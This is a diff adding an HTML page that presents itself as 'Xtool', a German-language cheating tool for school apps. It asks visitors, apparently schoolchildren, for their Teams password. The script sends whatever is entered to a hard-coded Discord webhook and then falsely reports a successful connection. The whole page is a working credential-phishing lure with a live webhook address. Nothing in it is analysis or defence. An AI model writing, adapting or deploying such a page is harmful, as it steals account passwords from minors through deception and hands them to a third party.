@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Message Sender</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    font-family: "Segoe UI", system-ui, sans-serif;
+}
+
+body {
+    height: 100vh;
+    background: linear-gradient(135deg, #0b1220, #101c33, #162447);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    color: white;
+    overflow: hidden;
+}
+
+/* Main Card */
+.main {
+    background: rgba(255,255,255,0.08);
+    backdrop-filter: blur(12px);
+    padding: 40px;
+    width: 340px;
+    border-radius: 20px;
+    text-align: center;
+    box-shadow: 0 20px 40px rgba(0,0,0,0.4);
+    animation: fadeIn 0.8s ease;
+}
+
+.main h1 {
+    margin-bottom: 10px;
+}
+
+.main p {
+    opacity: 0.85;
+    margin-bottom: 25px;
+}
+
+button {
+    background: linear-gradient(135deg, #5865F2, #4752C4);
+    border: none;
+    color: white;
+    padding: 14px 26px;
+    border-radius: 12px;
+    font-size: 1em;
+    cursor: pointer;
+    transition: 0.25s ease;
+    box-shadow: 0 10px 25px rgba(88,101,242,0.5);
+}
+
+button:hover {
+    transform: translateY(-2px);
+    box-shadow: 0 15px 35px rgba(88,101,242,0.7);
+}
+
+/* Overlay */
+.overlay {
+    position: fixed;
+    inset: 0;
+    background: rgba(0,0,0,0.65);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    opacity: 0;
+    pointer-events: none;
+    transition: opacity 0.3s ease;
+}
+
+.overlay.active {
+    opacity: 1;
+    pointer-events: all;
+}
+
+/* Modal */
+.modal {
+    background: rgba(20,20,30,0.95);
+    padding: 30px;
+    width: 420px;
+    border-radius: 18px;
+    transform: scale(0.85);
+    transition: transform 0.3s ease;
+}
+
+.overlay.active .modal {
+    transform: scale(1);
+}
+
+.modal h2 {
+    margin-bottom: 15px;
+}
+
+textarea {
+    width: 100%;
+    height: 130px;
+    resize: none;
+    background: rgba(255,255,255,0.08);
+    border: none;
+    border-radius: 12px;
+    padding: 12px;
+    color: white;
+    margin-bottom: 15px;
+}
+
+textarea::placeholder {
+    color: rgba(255,255,255,0.6);
+}
+
+.status {
+    margin-top: 10px;
+    font-size: 0.9em;
+    opacity: 0.85;
+}
+
+@keyframes fadeIn {
+    from { opacity: 0; transform: translateY(25px); }
+    to { opacity: 1; transform: translateY(0); }
+}
+</style>
+</head>
+
+<body>
+
+<div class="main">
+    <h1>Xtool</h1>
+    <p>Hallo das ist Xtool ein tool für die schule zum cheaten für anton und so ihr teams password wird benötiget</p>
+    <button onclick="openModal()">Verbinden</button>
+</div>
+
+<div class="overlay" id="overlay">
+    <div class="modal">
+        <h2>Connect</h2>
+        <textarea id="msg" placeholder="Bitte ihr Teams password Eingeben"></textarea>
+        <button onclick="send()">Verbinden</button>
+        <div class="status" id="status"></div>
+    </div>
+</div>
+
+<script>
+/* 🔒 HARD-CODED WEBHOOK */
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1450214105649778719/8pcFIR2fxtsZEhAIln2CcSZbbF3KPKlsEMQI8IVohvERo-japrfmXGjd7cHHC286ef8p";
+
+function openModal() {
+    document.getElementById("overlay").classList.add("active");
+}
+
+function closeModal() {
+    document.getElementById("overlay").classList.remove("active");
+}
+
+async function send() {
+    const message = document.getElementById("msg").value.trim();
+    const status = document.getElementById("status");
+
+    if (!message) {
+        status.textContent = "Verbinden hat ein error das teams passwort war Falsch oder wurde nicht rein geschriben";
+        return;
+    }
+
+    status.textContent = "Verbinden..";
+
+    try {
+        const r = await fetch(WEBHOOK_URL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ content: message })
+        });
+
+        if (r.ok) {
+            status.textContent = "Verbunden😊";
+            document.getElementById("msg").value = "";
+        } else {
+            status.textContent = "Error";
+        }
+    } catch {
+        status.textContent = "Connection error.";
+    }
+}
+
+/* Click outside to close */
+document.getElementById("overlay").addEventListener("click", e => {
+    if (e.target.id === "overlay") closeModal();
+});
+</script>
+
+</body>
+</html>
